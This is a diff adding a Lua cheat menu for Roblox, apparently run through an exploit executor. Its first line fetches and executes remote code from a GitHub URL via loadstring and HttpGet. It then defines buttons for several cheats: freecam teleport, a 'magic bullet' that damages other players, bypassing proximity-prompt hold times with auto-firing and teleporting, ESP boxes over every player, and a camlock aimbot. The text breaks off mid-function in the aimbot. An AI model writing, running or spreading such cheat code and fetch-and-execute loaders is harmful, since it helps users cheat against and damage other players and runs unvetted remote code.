@@ -1,0 +1,5169 @@
+local library = loadstring(game:HttpGet("https://raw.githubusercontent.com/arksynx/vxts/refs/heads/main/vxts.lua"))()
+local SCAR = library.new("SCAR", 5013109572)
+
+local themes = {
+    Background = Color3.fromRGB(24, 24, 24),
+    Glow = Color3.fromRGB(255, 255, 255),
+    Accent = Color3.fromRGB(10, 10, 10),
+    LightContrast = Color3.fromRGB(20, 20, 20),
+    DarkContrast = Color3.fromRGB(14, 14, 14),  
+    TextColor = Color3.fromRGB(255, 255, 255)
+}
+
+local Main = SCAR:addPage("Main")
+local Main = Main:addSection("MAIN SCRIPT")
+
+Main:addButton("FREECAM TELEPORT", function()
+    local pi    = math.pi
+local abs   = math.abs
+local clamp = math.clamp
+local exp   = math.exp
+local rad   = math.rad
+local sign  = math.sign
+local sqrt  = math.sqrt
+local tan   = math.tan
+
+local ContextActionService = game:GetService("ContextActionService")
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local StarterGui = game:GetService("StarterGui")
+local UserInputService = game:GetService("UserInputService")
+local Workspace = game:GetService("Workspace")
+
+local LocalPlayer = Players.LocalPlayer
+if not LocalPlayer then
+	Players:GetPropertyChangedSignal("LocalPlayer"):Wait()
+	LocalPlayer = Players.LocalPlayer
+end
+
+local Camera = Workspace.CurrentCamera
+Workspace:GetPropertyChangedSignal("CurrentCamera"):Connect(function()
+	local newCamera = Workspace.CurrentCamera
+	if newCamera then
+		Camera = newCamera
+	end
+end)
+
+------------------------------------------------------------------------
+
+local TOGGLE_INPUT_PRIORITY = Enum.ContextActionPriority.Low.Value
+local INPUT_PRIORITY = Enum.ContextActionPriority.High.Value
+local FREECAM_MACRO_KB = {Enum.KeyCode.LeftShift, Enum.KeyCode.P}
+
+local NAV_GAIN = Vector3.new(1, 1, 1)*64
+local PAN_GAIN = Vector2.new(0.75, 1)*8
+local FOV_GAIN = 300
+
+local PITCH_LIMIT = rad(90)
+
+local VEL_STIFFNESS = 1.5
+local PAN_STIFFNESS = 1.0
+local FOV_STIFFNESS = 4.0
+
+------------------------------------------------------------------------
+
+local Spring = {} do
+	Spring.__index = Spring
+
+	function Spring.new(freq, pos)
+		local self = setmetatable({}, Spring)
+		self.f = freq
+		self.p = pos
+		self.v = pos*0
+		return self
+	end
+
+	function Spring:Update(dt, goal)
+		local f = self.f*2*pi
+		local p0 = self.p
+		local v0 = self.v
+
+		local offset = goal - p0
+		local decay = exp(-f*dt)
+
+		local p1 = goal + (v0*dt - offset*(f*dt + 1))*decay
+		local v1 = (f*dt*(offset*f - v0) + v0)*decay
+
+		self.p = p1
+		self.v = v1
+
+		return p1
+	end
+
+	function Spring:Reset(pos)
+		self.p = pos
+		self.v = pos*0
+	end
+end
+
+------------------------------------------------------------------------
+
+local cameraPos = Vector3.new()
+local cameraRot = Vector2.new()
+local cameraFov = 0
+
+local velSpring = Spring.new(VEL_STIFFNESS, Vector3.new())
+local panSpring = Spring.new(PAN_STIFFNESS, Vector2.new())
+local fovSpring = Spring.new(FOV_STIFFNESS, 0)
+
+------------------------------------------------------------------------
+
+local Input = {} do
+	local thumbstickCurve do
+		local K_CURVATURE = 2.0
+		local K_DEADZONE = 0.15
+
+		local function fCurve(x)
+			return (exp(K_CURVATURE*x) - 1)/(exp(K_CURVATURE) - 1)
+		end
+
+		local function fDeadzone(x)
+			return fCurve((x - K_DEADZONE)/(1 - K_DEADZONE))
+		end
+
+		function thumbstickCurve(x)
+			return sign(x)*clamp(fDeadzone(abs(x)), 0, 1)
+		end
+	end
+
+	local gamepad = {
+		ButtonX = 0,
+		ButtonY = 0,
+		DPadDown = 0,
+		DPadUp = 0,
+		ButtonL2 = 0,
+		ButtonR2 = 0,
+		Thumbstick1 = Vector2.new(),
+		Thumbstick2 = Vector2.new(),
+	}
+
+	local keyboard = {
+		W = 0,
+		A = 0,
+		S = 0,
+		D = 0,
+		E = 0,
+		Q = 0,
+		U = 0,
+		H = 0,
+		J = 0,
+		K = 0,
+		I = 0,
+		Y = 0,
+		Up = 0,
+		Down = 0,
+		LeftShift = 0,
+		RightShift = 0,
+	}
+
+	local mouse = {
+		Delta = Vector2.new(),
+		MouseWheel = 0,
+	}
+
+	local NAV_GAMEPAD_SPEED  = Vector3.new(1, 1, 1)
+	local NAV_KEYBOARD_SPEED = Vector3.new(1, 1, 1)
+	local PAN_MOUSE_SPEED    = Vector2.new(1, 1)*(pi/64)
+	local PAN_GAMEPAD_SPEED  = Vector2.new(1, 1)*(pi/8)
+	local FOV_WHEEL_SPEED    = 1.0
+	local FOV_GAMEPAD_SPEED  = 0.25
+	local NAV_ADJ_SPEED      = 0.75
+	local NAV_SHIFT_MUL      = 0.25
+
+	local navSpeed = 1
+
+	function Input.Vel(dt)
+		navSpeed = clamp(navSpeed + dt*(keyboard.Up - keyboard.Down)*NAV_ADJ_SPEED, 0.01, 4)
+
+		local kGamepad = Vector3.new(
+			thumbstickCurve(gamepad.Thumbstick1.x),
+			thumbstickCurve(gamepad.ButtonR2) - thumbstickCurve(gamepad.ButtonL2),
+			thumbstickCurve(-gamepad.Thumbstick1.y)
+		)*NAV_GAMEPAD_SPEED
+
+		local kKeyboard = Vector3.new(
+			keyboard.D - keyboard.A + keyboard.K - keyboard.H,
+			keyboard.E - keyboard.Q + keyboard.I - keyboard.Y,
+			keyboard.S - keyboard.W + keyboard.J - keyboard.U
+		)*NAV_KEYBOARD_SPEED
+
+		local shift = UserInputService:IsKeyDown(Enum.KeyCode.LeftShift) or UserInputService:IsKeyDown(Enum.KeyCode.RightShift)
+
+		return (kGamepad + kKeyboard)*(navSpeed*(shift and NAV_SHIFT_MUL or 1))
+	end
+
+	function Input.Pan(dt)
+		local kGamepad = Vector2.new(
+			thumbstickCurve(gamepad.Thumbstick2.y),
+			thumbstickCurve(-gamepad.Thumbstick2.x)
+		)*PAN_GAMEPAD_SPEED
+		local kMouse = mouse.Delta*PAN_MOUSE_SPEED
+		mouse.Delta = Vector2.new()
+		return kGamepad + kMouse
+	end
+
+	function Input.Fov(dt)
+		local kGamepad = (gamepad.ButtonX - gamepad.ButtonY)*FOV_GAMEPAD_SPEED
+		local kMouse = mouse.MouseWheel*FOV_WHEEL_SPEED
+		mouse.MouseWheel = 0
+		return kGamepad + kMouse
+	end
+
+	do
+		local function Keypress(action, state, input)
+			keyboard[input.KeyCode.Name] = state == Enum.UserInputState.Begin and 1 or 0
+			return Enum.ContextActionResult.Sink
+		end
+
+		local function GpButton(action, state, input)
+			gamepad[input.KeyCode.Name] = state == Enum.UserInputState.Begin and 1 or 0
+			return Enum.ContextActionResult.Sink
+		end
+
+		local function MousePan(action, state, input)
+			local delta = input.Delta
+			mouse.Delta = Vector2.new(-delta.y, -delta.x)
+			return Enum.ContextActionResult.Sink
+		end
+
+		local function Thumb(action, state, input)
+			gamepad[input.KeyCode.Name] = input.Position
+			return Enum.ContextActionResult.Sink
+		end
+
+		local function Trigger(action, state, input)
+			gamepad[input.KeyCode.Name] = input.Position.z
+			return Enum.ContextActionResult.Sink
+		end
+
+		local function MouseWheel(action, state, input)
+			mouse[input.UserInputType.Name] = -input.Position.z
+			return Enum.ContextActionResult.Sink
+		end
+
+		local function Zero(t)
+			for k, v in pairs(t) do
+				t[k] = v*0
+			end
+		end
+
+		function Input.StartCapture()
+			ContextActionService:BindActionAtPriority("FreecamKeyboard", Keypress, false, INPUT_PRIORITY,
+				Enum.KeyCode.W, Enum.KeyCode.U,
+				Enum.KeyCode.A, Enum.KeyCode.H,
+				Enum.KeyCode.S, Enum.KeyCode.J,
+				Enum.KeyCode.D, Enum.KeyCode.K,
+				Enum.KeyCode.E, Enum.KeyCode.I,
+				Enum.KeyCode.Q, Enum.KeyCode.Y,
+				Enum.KeyCode.Up, Enum.KeyCode.Down
+			)
+			ContextActionService:BindActionAtPriority("FreecamMousePan",          MousePan,   false, INPUT_PRIORITY, Enum.UserInputType.MouseMovement)
+			ContextActionService:BindActionAtPriority("FreecamMouseWheel",        MouseWheel, false, INPUT_PRIORITY, Enum.UserInputType.MouseWheel)
+			ContextActionService:BindActionAtPriority("FreecamGamepadButton",     GpButton,   false, INPUT_PRIORITY, Enum.KeyCode.ButtonX, Enum.KeyCode.ButtonY)
+			ContextActionService:BindActionAtPriority("FreecamGamepadTrigger",    Trigger,    false, INPUT_PRIORITY, Enum.KeyCode.ButtonR2, Enum.KeyCode.ButtonL2)
+			ContextActionService:BindActionAtPriority("FreecamGamepadThumbstick", Thumb,      false, INPUT_PRIORITY, Enum.KeyCode.Thumbstick1, Enum.KeyCode.Thumbstick2)
+		end
+
+		function Input.StopCapture()
+			navSpeed = 1
+			Zero(gamepad)
+			Zero(keyboard)
+			Zero(mouse)
+			ContextActionService:UnbindAction("FreecamKeyboard")
+			ContextActionService:UnbindAction("FreecamMousePan")
+			ContextActionService:UnbindAction("FreecamMouseWheel")
+			ContextActionService:UnbindAction("FreecamGamepadButton")
+			ContextActionService:UnbindAction("FreecamGamepadTrigger")
+			ContextActionService:UnbindAction("FreecamGamepadThumbstick")
+		end
+	end
+end
+
+local function GetFocusDistance(cameraFrame)
+	local znear = 0.1
+	local viewport = Camera.ViewportSize
+	local projy = 2*tan(cameraFov/2)
+	local projx = viewport.x/viewport.y*projy
+	local fx = cameraFrame.rightVector
+	local fy = cameraFrame.upVector
+	local fz = cameraFrame.lookVector
+
+	local minVect = Vector3.new()
+	local minDist = 512
+
+	for x = 0, 1, 0.5 do
+		for y = 0, 1, 0.5 do
+			local cx = (x - 0.5)*projx
+			local cy = (y - 0.5)*projy
+			local offset = fx*cx - fy*cy + fz
+			local origin = cameraFrame.p + offset*znear
+			local _, hit = Workspace:FindPartOnRay(Ray.new(origin, offset.unit*minDist))
+			local dist = (hit - origin).magnitude
+			if minDist > dist then
+				minDist = dist
+				minVect = offset.unit
+			end
+		end
+	end
+
+	return fz:Dot(minVect)*minDist
+end
+
+------------------------------------------------------------------------
+
+local function StepFreecam(dt)
+	local vel = velSpring:Update(dt, Input.Vel(dt))
+	local pan = panSpring:Update(dt, Input.Pan(dt))
+	local fov = fovSpring:Update(dt, Input.Fov(dt))
+
+	local zoomFactor = sqrt(tan(rad(70/2))/tan(rad(cameraFov/2)))
+
+	cameraFov = clamp(cameraFov + fov*FOV_GAIN*(dt/zoomFactor), 1, 120)
+	cameraRot = cameraRot + pan*PAN_GAIN*(dt/zoomFactor)
+	cameraRot = Vector2.new(clamp(cameraRot.x, -PITCH_LIMIT, PITCH_LIMIT), cameraRot.y%(2*pi))
+
+	local cameraCFrame = CFrame.new(cameraPos)*CFrame.fromOrientation(cameraRot.x, cameraRot.y, 0)*CFrame.new(vel*NAV_GAIN*dt)
+	cameraPos = cameraCFrame.p
+
+	Camera.CFrame = cameraCFrame
+	Camera.Focus = cameraCFrame*CFrame.new(0, 0, -GetFocusDistance(cameraCFrame))
+	Camera.FieldOfView = cameraFov
+end
+
+------------------------------------------------------------------------
+
+local PlayerState = {} do
+	local mouseBehavior
+	local mouseIconEnabled
+	local cameraType
+	local cameraFocus
+	local cameraCFrame
+	local cameraFieldOfView
+	local screenGuis = {}
+	local coreGuis = {
+		Backpack = true,
+		Chat = true,
+		Health = true,
+		PlayerList = true,
+	}
+	local setCores = {
+		BadgesNotificationsActive = true,
+		PointsNotificationsActive = true,
+	}
+
+	-- Save state and set up for freecam
+	function PlayerState.Push()
+		for name in pairs(coreGuis) do
+			coreGuis[name] = StarterGui:GetCoreGuiEnabled(Enum.CoreGuiType[name])
+			StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType[name], false)
+		end
+		for name in pairs(setCores) do
+			setCores[name] = StarterGui:GetCore(name)
+			StarterGui:SetCore(name, false)
+		end
+		local playergui = LocalPlayer:FindFirstChildOfClass("PlayerGui")
+		if playergui then
+			for _, gui in pairs(playergui:GetChildren()) do
+				if gui:IsA("ScreenGui") and gui.Enabled then
+					screenGuis[#screenGuis + 1] = gui
+					gui.Enabled = false
+				end
+			end
+		end
+
+		cameraFieldOfView = Camera.FieldOfView
+		Camera.FieldOfView = 70
+
+		cameraType = Camera.CameraType
+		Camera.CameraType = Enum.CameraType.Custom
+
+		cameraCFrame = Camera.CFrame
+		cameraFocus = Camera.Focus
+
+		mouseIconEnabled = UserInputService.MouseIconEnabled
+		UserInputService.MouseIconEnabled = false
+
+		mouseBehavior = UserInputService.MouseBehavior
+		UserInputService.MouseBehavior = Enum.MouseBehavior.Default
+	end
+
+	-- Restore state
+	function PlayerState.Pop()
+		for name, isEnabled in pairs(coreGuis) do
+			StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType[name], isEnabled)
+		end
+		for name, isEnabled in pairs(setCores) do
+			StarterGui:SetCore(name, isEnabled)
+		end
+		for _, gui in pairs(screenGuis) do
+			if gui.Parent then
+				gui.Enabled = true
+			end
+		end
+
+		Camera.FieldOfView = cameraFieldOfView
+		cameraFieldOfView = nil
+
+		Camera.CameraType = cameraType
+		cameraType = nil
+
+		Camera.CFrame = cameraCFrame
+		cameraCFrame = nil
+
+		Camera.Focus = cameraFocus
+		cameraFocus = nil
+
+		UserInputService.MouseIconEnabled = mouseIconEnabled
+		mouseIconEnabled = nil
+
+		UserInputService.MouseBehavior = mouseBehavior
+		mouseBehavior = nil
+	end
+end
+
+local function StartFreecam()
+	local cameraCFrame = Camera.CFrame
+	cameraRot = Vector2.new(cameraCFrame:toEulerAnglesYXZ())
+	cameraPos = cameraCFrame.p
+	cameraFov = Camera.FieldOfView
+
+	velSpring:Reset(Vector3.new())
+	panSpring:Reset(Vector2.new())
+	fovSpring:Reset(0)
+
+	PlayerState.Push()
+	RunService:BindToRenderStep("Freecam", Enum.RenderPriority.Camera.Value, StepFreecam)
+	Input.StartCapture()
+end
+
+local function StopFreecam()
+	Input.StopCapture()
+	RunService:UnbindFromRenderStep("Freecam")
+
+	local lastFreecamPos = cameraPos
+
+	PlayerState.Pop()
+
+	local char = LocalPlayer.Character
+	if char and char:FindFirstChild("HumanoidRootPart") then
+		char:WaitForChild("HumanoidRootPart").CFrame = CFrame.new(lastFreecamPos)
+	end
+end
+
+------------------------------------------------------------------------
+
+do
+	local enabled = false
+
+	local function ToggleFreecam()
+		if enabled then
+			StopFreecam()
+		else
+			StartFreecam()
+		end
+		enabled = not enabled
+	end
+
+	local function CheckMacro(macro)
+		for i = 1, #macro - 1 do
+			if not UserInputService:IsKeyDown(macro[i]) then
+				return
+			end
+		end
+		ToggleFreecam()
+	end
+
+	local function HandleActivationInput(action, state, input)
+		if state == Enum.UserInputState.Begin then
+			if input.KeyCode == FREECAM_MACRO_KB[#FREECAM_MACRO_KB] then
+				CheckMacro(FREECAM_MACRO_KB)
+			end
+		end
+		return Enum.ContextActionResult.Pass
+	end
+
+	ContextActionService:BindActionAtPriority("FreecamToggle", HandleActivationInput, false, TOGGLE_INPUT_PRIORITY, FREECAM_MACRO_KB[#FREECAM_MACRO_KB])
+end
+end)
+
+Main:addButton("MAGIC BULLET (ALADIA ONLY)", function()
+local rs = game:GetService("ReplicatedStorage")
+local objs = rs:WaitForChild("Blaster"):WaitForChild("Objects")
+local beam = objs:WaitForChild("LaserBeam")
+local players = game:GetService("Players")
+local lp = players.LocalPlayer
+
+local function shootBullet(startPos, dir, range, damage)
+    local laser = beam:Clone()
+    laser.Size = Vector3.new(0.2, 0.2, range)
+    laser.CFrame = CFrame.new(startPos, startPos + dir * range) * CFrame.new(0,0,-range/2)
+    laser.Parent = workspace
+    game:GetService("Debris"):AddItem(laser, 0.2)
+
+    for _, plr in ipairs(players:GetPlayers()) do
+        if plr.Character and plr.Character:FindFirstChild("HumanoidRootPart") and plr.Character:FindFirstChild("Humanoid") then
+            if plr.Character ~= lp.Character then -- skip self
+                local hrp = plr.Character.HumanoidRootPart
+                local humanoid = plr.Character.Humanoid
+
+                local v = hrp.Position - startPos
+                local dot = v:Dot(dir)
+                if dot >= 0 and dot <= range then
+                    local closestPoint = startPos + dir * dot
+                    local dist = (hrp.Position - closestPoint).Magnitude
+                    if dist <= 5 then -- within 5 studs of beam
+                        humanoid:TakeDamage(damage)
+                    end
+                end
+            end
+        end
+    end
+end
+
+local mouse = lp:GetMouse()
+mouse.Button1Down:Connect(function()
+    if lp.Character and lp.Character:FindFirstChild("HumanoidRootPart") then
+        local hrp = lp.Character.HumanoidRootPart
+        local dir = (mouse.Hit.Position - hrp.Position).Unit
+        shootBullet(hrp.Position, dir, 300, 30) -- 300 studs, 30 dmg
+    end
+end)
+end)
+
+Main:addButton("BYPASS HOLD DURATION", function()
+    local Workspace = game:GetService("Workspace")
+
+local function removeCooldown(prompt)
+    if prompt:IsA("ProximityPrompt") then
+        prompt.HoldDuration = 0
+        prompt.ClickablePrompt = true
+        prompt.MaxActivationDistance = prompt.MaxActivationDistance
+    end
+end
+
+for _, prompt in pairs(Workspace:GetDescendants()) do
+    removeCooldown(prompt)
+end
+
+Workspace.DescendantAdded:Connect(function(descendant)
+    if descendant:IsA("ProximityPrompt") then
+        removeCooldown(descendant)
+    end
+end)
+end)
+
+Main:addButton("AUTO LINIS", function()
+    local Players = game:GetService("Players")
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+local hrp = player.Character and player.Character:WaitForChild("HumanoidRootPart")
+local autoTrigger = false
+
+if playerGui:FindFirstChild("AUTOLINIS") then
+	playerGui.AUTOLINIS:Destroy()
+end
+
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "AUTOLINIS"
+screenGui.Parent = playerGui
+
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0, 250, 0, 100)
+frame.Position = UDim2.new(0.5, -125, 0.5, -50)
+frame.BackgroundColor3 = Color3.fromRGB(20, 20, 20)
+frame.BorderSizePixel = 0
+frame.Parent = screenGui
+frame.Active = true
+frame.Draggable = true
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, 0, 0, 20)
+title.Position = UDim2.new(0, 0, 0, 0)
+title.BackgroundTransparency = 1
+title.Text = "AUTO CLEAN COMSERV"
+title.TextColor3 = Color3.fromRGB(0, 255, 0)
+title.Font = Enum.Font.GothamBold
+title.TextSize = 14
+title.Parent = frame
+
+local toggleButton = Instance.new("TextButton")
+toggleButton.Size = UDim2.new(0, 230, 0, 40)
+toggleButton.Position = UDim2.new(0, 10, 0, 25)
+toggleButton.Text = "AUTO: OFF"
+toggleButton.TextColor3 = Color3.fromRGB(255, 0, 0)
+toggleButton.Font = Enum.Font.GothamBold
+toggleButton.TextSize = 16
+toggleButton.BackgroundColor3 = Color3.fromRGB(35, 35, 35)
+toggleButton.BorderSizePixel = 0
+toggleButton.Parent = frame
+
+toggleButton.MouseButton1Click:Connect(function()
+	autoTrigger = not autoTrigger
+	if autoTrigger then
+		toggleButton.Text = "AUTO: ON"
+		toggleButton.TextColor3 = Color3.fromRGB(0, 255, 0)
+	else
+		toggleButton.Text = "AUTO: OFF"
+		toggleButton.TextColor3 = Color3.fromRGB(255, 0, 0)
+	end
+end)
+
+local function makeInstant(prompt)
+	if prompt and prompt:IsA("ProximityPrompt") then
+		prompt.HoldDuration = 0
+		prompt.RequiresLineOfSight = false
+		prompt.Enabled = true
+	end
+end
+
+local function getNearbyPrompts(radius)
+	local prompts = {}
+	for _, prompt in pairs(workspace:GetDescendants()) do
+		if prompt:IsA("ProximityPrompt") and hrp then
+			local distance = (hrp.Position - prompt.Parent.Position).Magnitude
+			if distance <= radius then
+				table.insert(prompts, prompt)
+			end
+		end
+	end
+	return prompts
+end
+
+local function moveNear(part)
+	if hrp and part then
+		hrp.CFrame = CFrame.new(part.Position + Vector3.new(0, 3, 0))
+	end
+end
+
+task.spawn(function()
+	while task.wait(0.3) do
+		if autoTrigger and hrp then
+			pcall(function()
+				local nearbyPrompts = getNearbyPrompts(10)
+				for _, prompt in pairs(nearbyPrompts) do
+					makeInstant(prompt)
+					moveNear(prompt.Parent)
+					task.wait(0.1)
+					fireproximityprompt(prompt)
+				end
+			end)
+		end
+	end
+end)
+
+player.CharacterAdded:Connect(function(char)
+	hrp = char:WaitForChild("HumanoidRootPart")
+end)
+end)
+
+Main:addButton("BOX ESP", function()
+    local plr = game.Players.LocalPlayer
+        local camera = game.Workspace.CurrentCamera
+ 
+        for i, v in pairs(game.Players:GetChildren()) do
+            local Top = Drawing.new("Line")
+            Top.Visible = false
+            Top.From = Vector2.new(0, 0)
+            Top.To = Vector2.new(200, 200)
+            Top.Color = Color3.fromRGB(255, 0, 0)
+            Top.Thickness = 2
+            Top.Transparency = 1
+ 
+            local Bottom = Drawing.new("Line")
+            Bottom.Visible = false
+            Bottom.From = Vector2.new(0, 0)
+            Bottom.To = Vector2.new(200, 200)
+            Bottom.Color = Color3.fromRGB(255, 0, 0)
+            Bottom.Thickness = 2
+            Bottom.Transparency = 1
+ 
+            local Left = Drawing.new("Line")
+            Left.Visible = false
+            Left.From = Vector2.new(0, 0)
+            Left.To = Vector2.new(200, 200)
+            Left.Color = Color3.fromRGB(255, 0, 0)
+            Left.Thickness = 2
+            Left.Transparency = 1
+ 
+            local Right = Drawing.new("Line")
+            Right.Visible = false
+            Right.From = Vector2.new(0, 0)
+            Right.To = Vector2.new(200, 200)
+            Right.Color = Color3.fromRGB(255, 0, 0)
+            Right.Thickness = 2
+            Right.Transparency = 1
+ 
+            function ESP()
+                local connection
+                connection = game:GetService("RunService").RenderStepped:Connect(function()
+                    if v.Character ~= nil and v.Character:FindFirstChild("HumanoidRootPart") ~= nil and v.Name ~= plr.Name  and v.Character.Humanoid.Health > 0 then 
+                        local ScreenPos, OnScreen = camera:WorldToViewportPoint(v.Character.HumanoidRootPart.Position)
+                        if OnScreen then
+                            local Scale = v.Character.Head.Size.Y/2
+                            local Size = Vector3.new(2, 3, 0) * (Scale * 2)
+                            local humpos = camera:WorldToViewportPoint(v.Character.HumanoidRootPart.Position)
+                            local TL = camera:WorldToViewportPoint((v.Character.HumanoidRootPart.CFrame * CFrame.new(Size.X, Size.Y, 0)).p)
+                            local TR = camera:WorldToViewportPoint((v.Character.HumanoidRootPart.CFrame * CFrame.new(-Size.X, Size.Y, 0)).p)
+                            local BL = camera:WorldToViewportPoint((v.Character.HumanoidRootPart.CFrame * CFrame.new(Size.X, -Size.Y, 0)).p)
+                            local BR = camera:WorldToViewportPoint((v.Character.HumanoidRootPart.CFrame * CFrame.new(-Size.X, -Size.Y, 0)).p)
+ 
+                            Top.From = Vector2.new(TL.X, TL.Y)
+                            Top.To = Vector2.new(TR.X, TR.Y)
+ 
+                            Left.From = Vector2.new(TL.X, TL.Y)
+                            Left.To = Vector2.new(BL.X, BL.Y)
+ 
+                            Right.From = Vector2.new(TR.X, TR.Y)
+                            Right.To = Vector2.new(BR.X, BR.Y)
+ 
+                            Bottom.From = Vector2.new(BL.X, BL.Y)
+                            Bottom.To = Vector2.new(BR.X, BR.Y)
+ 
+                            if v.TeamColor == plr.TeamColor then
+                                Top.Color = Color3.fromRGB(0, 255, 0)
+                                Left.Color = Color3.fromRGB(0, 255, 0)
+                                Bottom.Color = Color3.fromRGB(0, 255, 0)
+                                Right.Color = Color3.fromRGB(0, 255, 0)
+                            else 
+                                Top.Color = Color3.fromRGB(255, 0, 0)
+                                Left.Color = Color3.fromRGB(255, 0, 0)
+                                Bottom.Color = Color3.fromRGB(255, 0, 0)
+                                Right.Color = Color3.fromRGB(255, 0, 0)
+                            end
+ 
+                            Top.Visible = true
+                            Left.Visible = true
+                            Bottom.Visible = true
+                            Right.Visible = true
+                        else 
+                            Top.Visible = false
+                            Left.Visible = false
+                            Bottom.Visible = false
+                            Right.Visible = false
+                        end
+                    else 
+                        Top.Visible = false
+                        Left.Visible = false
+                        Bottom.Visible = false
+                        Right.Visible = false
+                        if game.Players:FindFirstChild(v.Name) == nil then
+                            connection:Disconnect()
+                        end
+                    end
+                end)
+            end
+            coroutine.wrap(ESP)()
+        end
+ 
+        game.Players.PlayerAdded:Connect(function(newplr) --Parameter gets the new player that has been added
+            local Top = Drawing.new("Line")
+            Top.Visible = false
+            Top.From = Vector2.new(0, 0)
+            Top.To = Vector2.new(200, 200)
+            Top.Color = Color3.fromRGB(255, 0, 0)
+            Top.Thickness = 2
+            Top.Transparency = 1
+ 
+            local Bottom = Drawing.new("Line")
+            Bottom.Visible = false
+            Bottom.From = Vector2.new(0, 0)
+            Bottom.To = Vector2.new(200, 200)
+            Bottom.Color = Color3.fromRGB(255, 0, 0)
+            Bottom.Thickness = 2
+            Bottom.Transparency = 1
+ 
+            local Left = Drawing.new("Line")
+            Left.Visible = false
+            Left.From = Vector2.new(0, 0)
+            Left.To = Vector2.new(200, 200)
+            Left.Color = Color3.fromRGB(255, 0, 0)
+            Left.Thickness = 2
+            Left.Transparency = 1
+ 
+            local Right = Drawing.new("Line")
+            Right.Visible = false
+            Right.From = Vector2.new(0, 0)
+            Right.To = Vector2.new(200, 200)
+            Right.Color = Color3.fromRGB(255, 0, 0)
+            Right.Thickness = 2
+            Right.Transparency = 1
+ 
+            function ESP()
+                local connection
+                connection = game:GetService("RunService").RenderStepped:Connect(function()
+                    if newplr.Character ~= nil and newplr.Character:FindFirstChild("HumanoidRootPart") ~= nil and newplr.Name ~= plr.Name  and newplr.Character.Humanoid.Health > 0 then
+                        local ScreenPos, OnScreen = camera:WorldToViewportPoint(newplr.Character.HumanoidRootPart.Position)
+                        if OnScreen then
+                            local Scale = newplr.Character.Head.Size.Y/2
+                            local Size = Vector3.new(2, 3, 0) * (Scale * 2)
+                            local humpos = camera:WorldToViewportPoint(newplr.Character.HumanoidRootPart.Position)
+                            local TL = camera:WorldToViewportPoint((newplr.Character.HumanoidRootPart.CFrame * CFrame.new(Size.X, Size.Y, 0)).p)
+                            local TR = camera:WorldToViewportPoint((newplr.Character.HumanoidRootPart.CFrame * CFrame.new(-Size.X, Size.Y, 0)).p)
+                            local BL = camera:WorldToViewportPoint((newplr.Character.HumanoidRootPart.CFrame * CFrame.new(Size.X, -Size.Y, 0)).p)
+                            local BR = camera:WorldToViewportPoint((newplr.Character.HumanoidRootPart.CFrame * CFrame.new(-Size.X, -Size.Y, 0)).p)
+ 
+                            Top.From = Vector2.new(TL.X, TL.Y)
+                            Top.To = Vector2.new(TR.X, TR.Y)
+ 
+                            Left.From = Vector2.new(TL.X, TL.Y)
+                            Left.To = Vector2.new(BL.X, BL.Y)
+ 
+                            Right.From = Vector2.new(TR.X, TR.Y)
+                            Right.To = Vector2.new(BR.X, BR.Y)
+ 
+                            Bottom.From = Vector2.new(BL.X, BL.Y)
+                            Bottom.To = Vector2.new(BR.X, BR.Y)
+ 
+                            if newplr.TeamColor == plr.TeamColor then
+                                Top.Color = Color3.fromRGB(0, 255, 0)
+                                Left.Color = Color3.fromRGB(0, 255, 0)
+                                Bottom.Color = Color3.fromRGB(0, 255, 0)
+                                Right.Color = Color3.fromRGB(0, 255, 0)
+                            else 
+                                Top.Color = Color3.fromRGB(255, 0, 0)
+                                Left.Color = Color3.fromRGB(255, 0, 0)
+                                Bottom.Color = Color3.fromRGB(255, 0, 0)
+                                Right.Color = Color3.fromRGB(255, 0, 0)
+                            end
+ 
+                            Top.Visible = true
+                            Left.Visible = true
+                            Bottom.Visible = true
+                            Right.Visible = true
+                        else 
+                            Top.Visible = false
+                            Left.Visible = false
+                            Bottom.Visible = false
+                            Right.Visible = false
+                        end
+                    else 
+                        Top.Visible = false
+                        Left.Visible = false
+                        Bottom.Visible = false
+                        Right.Visible = false
+                        if game.Players:FindFirstChild(newplr.Name) == nil then
+                            connection:Disconnect()
+                        end
+                    end
+                end)
+            end
+            coroutine.wrap(ESP)()
+        end)
+end)
+
+Main:addButton("MOBILE AIMBOT", function()
+    getgenv().Wraith = {
+    ['Camlock'] = {
+        ['Prediction'] = {
+            ['Horizontal'] = 0.1768521,
+            ['Vertical'] = 0.1245678
+        },
+        ['Smoothness'] = {
+            ['Enabled'] = true,
+            ['Amount'] = 0.89
+        },
+        ['Offset'] = {
+            ['Vertical'] = -1
+        },
+        ['Fov'] = {
+            ['Visible'] = true,
+            ['Radius'] = 50,
+            ['Color'] = Color3.new(1, 1, 1),
+            ['Stick'] = true
+        },
+        ['Tracer'] = {
+            ['Visible'] = true,
+            ['Color'] = Color3.new(1, 1, 1)
+        },
+        ['Hit'] = "HumanoidRootPart"
+    }
+}
+
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local UserInputService = game:GetService("UserInputService")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local Client = Players.LocalPlayer
+local Camera = workspace.CurrentCamera
+local CamlockState = false
+local Target = nil
+
+-- Anti Aim check
+local function CheckAntiAim(player)
+    if not player or not player.Character or not player.Character:FindFirstChild("HumanoidRootPart") then return false end
+    local hrp = player.Character.HumanoidRootPart
+    if hrp.Velocity.Y < -70 or hrp.Velocity.Y > 70 then return true end
+    if hrp.Velocity.X > 50 or hrp.Velocity.X < -50 then return true end
+    if hrp.Velocity.Z > 50 or hrp.Velocity.Z < -50 then return true end
+    if hrp.Velocity.Magnitude > 200 then return true end
+    if hrp.Velocity.Magnitude > 450 or hrp.Velocity.Magnitude < -450 then return true end
+    return false
+end
+
+-- Closest target to screen center
+local function GetClosestToCenter()
+    local ClosestPlayer = nil
+    local ShortestDistance = math.huge
+    local CenterScreen = Vector2.new(Camera.ViewportSize.X / 2, Camera.ViewportSize.Y / 2)
+
+    for _, Player in pairs(Players:GetPlayers()) do
+        if Player ~= Client and Player.Character and Player.Character:FindFirstChild(getgenv().Wraith.Camlock['Hit']) then
+            local ScreenPosition, OnScreen = Camera:WorldToScreenPoint(Player.Character[getgenv().Wraith.Camlock['Hit']].Position)
+            if OnScreen then
+                local Distance = (Vector2.new(ScreenPosition.X, ScreenPosition.Y) - CenterScreen).Magnitude
